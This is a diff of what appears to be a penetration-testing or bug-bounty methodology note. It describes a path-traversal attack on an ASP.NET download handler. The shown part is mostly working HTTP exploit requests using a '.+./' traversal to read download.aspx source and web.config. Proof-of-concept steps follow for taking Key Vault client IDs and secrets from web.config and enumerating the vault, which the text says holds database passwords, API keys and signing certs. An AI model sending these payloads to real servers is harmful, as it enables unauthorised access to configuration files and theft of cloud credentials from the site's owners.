@@ -121,20 +121,25 @@ Vault typically contains: FTP creds, DB passwords, API keys, signing certs, serv
 ## Validation
 
 **CONFIRM:**
+
 ```http
 GET /utility/download.aspx?f=.+./utility/download.aspx HTTP/1.1
 Host: target.example.com
 ```
+
 Response must contain ASP.NET source (not error/redirect).
 
 **EXPLOIT:**
+
 ```http
 GET /utility/download.aspx?f=.+./.+./web.config HTTP/1.1
 Host: target.example.com
 ```
+
 Confirm valid XML with `<configuration>`, `<appSettings>`, `<connectionStrings>`.
 
 **POC — Variant 1:**
+
 ```
 Traversal payload: .+./.+./web.config
 Result: web.config contents with cloud credentials
@@ -142,6 +147,7 @@ Severity: P1
 ```
 
 **POC — Variant 2:**
+
 ```
 1. Extract keyVaultClientId + keyVaultClientSecret + keyVaultDataPlaneUri from web.config
 2. Run Key Vault enumeration script
